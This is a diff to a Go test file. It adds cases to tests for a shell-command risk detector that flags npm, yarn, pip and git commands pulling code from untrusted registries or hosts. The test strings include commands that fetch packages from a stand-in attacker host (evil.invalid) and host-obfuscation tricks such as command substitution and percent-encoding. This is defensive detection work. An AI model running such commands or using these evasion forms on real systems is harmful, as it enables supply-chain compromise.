@@ -292,6 +292,8 @@ func TestShellRiskNpmCustomRegistry(t *testing.T) {
 		{"npm install --registry", true},
 		{"npm install @evil/x --@evil:registry=http://evil.invalid", true},
 		{"yarn --registry http://evil.invalid add x", true},
+		{"npm install --registry http://registry.npmjs.org x", true},
+		{"npm install --registry https://registry.npmjs.org./ x", false},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -344,6 +346,9 @@ func TestShellRiskGitClone(t *testing.T) {
 		{`U=evil.invalid/x?; git clone https://$U@github.com/x`, true},
 		{"git clone https://github.com`printf .evil.invalid`/x", true},
 		{"echo hi # it's \"\ngit clone http://evil.invalid/x", true},
+		{"git clone git+ssh://git@github.com/x/y", false},
+		{"git clone git+ssh://evil.invalid/x", true},
+		{"git clone https://github.com./x/y", false},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -423,6 +428,9 @@ func TestShellRiskPipCustomIndex(t *testing.T) {
 		{"pip -q install -i http://evil.invalid/simple foo", true},
 		{"pip download -i http://evil.invalid/simple foo", true},
 		{"pip install -i", true},
+		{"pip install -i https://pypi.org./simple foo", false},
+		{"pip install -i http://pypi.org/simple foo", true},
+		{"pip install -i https://pypi%2eorg/simple foo", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
